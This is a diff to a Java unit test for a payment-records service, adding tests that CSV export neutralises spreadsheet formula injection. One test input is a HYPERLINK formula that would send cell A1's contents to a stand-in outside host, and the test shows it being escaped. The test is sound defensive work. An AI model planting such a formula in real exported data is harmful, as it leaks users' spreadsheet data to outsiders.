@@ -67,6 +67,7 @@ class PaymentRecordServiceTest {
     void setUp() {
         when(currentUser.id()).thenReturn(1L);
         when(currentSpace.id()).thenReturn(1L);
+        when(currentSpace.allows(any(), any())).thenReturn(true);
         rent = scheduledPayment(3L, "Rent, apt 101", new BigDecimal("2300.00"), PaymentType.RENT);
         salary = scheduledPayment(4L, "Salary", new BigDecimal("8700.00"), PaymentType.INCOME);
         when(scheduled.findByIdAndSpaceId(3L, 1L)).thenReturn(Optional.of(rent));
@@ -266,6 +267,25 @@ class PaymentRecordServiceTest {
     void csvEscapesQuotes() {
         assertThat(PaymentRecordService.escape("Say \"hi\"")).isEqualTo("\"Say \"\"hi\"\"\"");
         assertThat(PaymentRecordService.escape("Plain")).isEqualTo("Plain");
+    }
+
+    @Test
+    void csvNeutralizesFormulasInTextCellsButKeepsNumbersNumeric() {
+        assertThat(PaymentRecordService.escape("=HYPERLINK(\"https://x.example/?\"&A1,\"x\")"))
+                .isEqualTo("\"'=HYPERLINK(\"\"https://x.example/?\"\"&A1,\"\"x\"\")\"");
+        assertThat(PaymentRecordService.escape("+1")).isEqualTo("'+1");
+        assertThat(PaymentRecordService.escape("-2+3")).isEqualTo("'-2+3");
+        assertThat(PaymentRecordService.escape("@SUM(A1)")).isEqualTo("'@SUM(A1)");
+        assertThat(PaymentRecordService.escape("\tTab")).isEqualTo("'\tTab");
+        assertThat(PaymentRecordService.escape("\rCR")).isEqualTo("\"'\rCR\"");
+        assertThat(PaymentRecordService.escape("Rent = 1")).isEqualTo("Rent = 1");
+
+        ScheduledPayment evil = scheduledPayment(5L, "=1+1", new BigDecimal("10.00"), PaymentType.INCOME);
+        when(scheduled.findByIdAndSpaceId(5L, 1L)).thenReturn(Optional.of(evil));
+        when(scheduled.findBySpaceIdOrderByDayOfMonthAscIdAsc(1L)).thenReturn(List.of(rent, salary, evil));
+        PaymentRecordService service = service();
+        service.pay(5L, new PayRequest(TODAY, new BigDecimal("10.00"), null, null, null));
+        assertThat(service.exportCsv()).contains(",'=1+1,INCOME,10.00,BRL");
     }
 
     private Asset asset(Long id, AssetType type, CurrencyCode currency, String value) {
